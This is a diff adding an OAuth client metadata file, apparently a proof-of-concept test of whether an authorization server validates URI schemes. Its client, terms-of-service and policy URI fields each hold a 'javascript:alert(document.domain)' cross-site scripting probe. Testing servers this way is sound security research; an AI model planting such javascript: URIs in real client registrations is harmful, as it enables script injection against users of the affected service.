@@ -1,0 +1,15 @@
+{
+  "client_id": "https://raw.githubusercontent.com/aaka3h/cimd-url-check/main/oauth-client.json",
+  "client_name": "URI scheme check",
+  "client_uri": "javascript:alert(document.domain)",
+  "logo_uri": "https://www.fastmail.com/favicon.ico",
+  "tos_uri": "javascript:alert(document.domain)",
+  "policy_uri": "javascript:alert(document.domain)",
+  "redirect_uris": [
+    "http://127.0.0.1:17321/cb"
+  ],
+  "grant_types": ["authorization_code", "refresh_token"],
+  "response_types": ["code"],
+  "token_endpoint_auth_method": "none",
+  "scope": "openid"
+}
